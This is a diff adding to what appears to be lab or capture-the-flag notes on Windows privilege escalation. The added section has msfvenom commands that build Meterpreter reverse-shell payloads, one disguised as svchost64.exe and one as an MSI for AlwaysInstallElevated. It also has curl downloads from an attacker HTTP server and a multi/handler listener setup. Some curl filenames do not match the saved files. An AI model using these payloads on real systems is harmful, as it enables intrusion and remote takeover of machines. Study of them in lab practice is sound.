@@ -89,3 +89,51 @@ Just a nice little trick I found
 
 ### Task 3 Skipped due to WinPEAs not working
 
+## Task 4 exploitations
+---
+
+### Creating a regular 64 bit exe for startup folder as well as MSI for AlwaysInstalledElevated
+
+ On Kali enter the following commands 
+```
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<KALI_IP> LPORT=PORT -f exe > svchost64.exe
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<KALI_IP> LPORT=PORT -f msi > elevate.msi
+
+python3 -m http.server 8000
+```
+
+Then on windows 
+```
+curl.exe http://<KALI_IP>:8000/svchost.exe -o svchost64.exe
+curl.exe http://<KALI_IP>:8000/missing.exe -o elevate.msi
+
+```
+
+back again to kali to open msf console 
+`msfconsole -q`
+
+Then we are going to input the following 
+
+```
+jobs -K 
+use exploit/multi/handler
+set payload windows/x64/meterpreter/reverse_tcp
+set LHOST <IP>
+set LPORT <PORT>
+set ExitOnSession false
+exploit -j
+
+jobs 
+```
+the `jobs` at the end is to check and verify 
+
+<img width="982" height="651" alt="image" src="https://github.com/user-attachments/assets/e5529397-46be-40b6-a2e8-5607396ee1b1" />
+
+
+---
+## Exploiting Privileges 
+
+#
+
+
+
